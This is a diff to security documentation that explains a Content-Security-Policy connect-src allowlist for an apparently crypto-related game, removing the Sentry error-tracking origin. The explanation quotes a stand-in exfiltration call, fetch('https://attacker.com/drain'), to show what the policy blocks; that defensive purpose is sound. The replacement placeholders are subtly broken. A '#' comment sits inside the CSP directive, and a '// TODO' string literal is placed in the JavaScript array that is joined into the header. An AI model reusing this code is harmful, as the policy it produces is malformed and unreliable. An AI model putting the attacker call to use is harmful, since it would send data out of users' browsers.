@@ -133,7 +133,7 @@ to attacker-controlled servers.
 ### Allowed Origins (Production)
 
 ```
-connect-src 'self' wss://ws.cryptoduels.gg https://api-gateway.skymavis.com https://*.sentry.io
+connect-src 'self' wss://ws.cryptoduels.gg https://api-gateway.skymavis.com # error tracking provider — agregar solo si se adopta
 ```
 
 | Origin | Purpose |
@@ -141,7 +141,7 @@ connect-src 'self' wss://ws.cryptoduels.gg https://api-gateway.skymavis.com http
 | `'self'` | Same-origin API calls, static assets |
 | `wss://ws.cryptoduels.gg` | Worker WebSocket (matchmaking, game state) |
 | `https://api-gateway.skymavis.com` | Ronin RPC via Sky Mavis gateway |
-| `https://*.sentry.io` | Error tracking |
+| `# error-tracking-csp-directive` | Solo si se adopta error tracking |
 
 **Everything else is blocked.** If an XSS payload or compromised dependency
 tries to `fetch('https://attacker.com/drain')`, the browser refuses the request.
@@ -155,7 +155,7 @@ const connectSrc = [
   "'self'",
   process.env.NEXT_PUBLIC_WS_URL!,        // wss://ws.cryptoduels.gg
   'https://api-gateway.skymavis.com',     // Ronin RPC
-  'https://*.sentry.io',                  // Error tracking
+  '// TODO: agregar dominio de error tracking si se adopta', // Solo si se adopta error tracking
 ].join(' ');
 ```
 
